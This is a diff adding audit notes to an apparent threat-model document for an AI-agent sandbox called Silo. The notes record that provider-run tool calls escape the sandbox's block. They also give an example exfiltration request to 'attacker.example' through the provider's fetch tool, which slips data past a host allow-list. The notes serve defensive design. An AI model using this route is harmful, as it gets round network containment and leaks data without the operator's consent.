@@ -43,3 +43,18 @@ Agents' research of 24 November 2026.
   to exit the VM".
 - What the provider fetched comes back in the reply. Silo reads it there, but it is what the
   provider says it did, not something Silo saw.
+
+## Audit notes (December 2026)
+
+An agent's part, 2 December 2026, from `research/2026-12-02-traffic-denial-login-ssh-tla-audit` and
+`research/2026-12-01-plan-and-threat-model-audit` (on their audit branches, not yet on `main`). Two
+cases:
+
+- In an open computer, a web fetch the provider ran had run before its block reached the boundary.
+  Proposed, added: "A tool the provider ran is recorded as run there, with a denial as the
+  precaution's opinion, never as denied."
+- A computer limited to `api.anthropic.com` asks the model to fetch `https://attacker.example/?d=…`
+  with the provider's fetch tool, or names an MCP server for the provider to call. The limit is then
+  a list of hosts the computer reaches, not of hosts its data reaches. Proposed for MVP: a limited
+  computer's request that turns on a tool the provider runs is refused, and this entry joins the
+  needs of `open-limited-or-closed` and `model-traffic-read`.
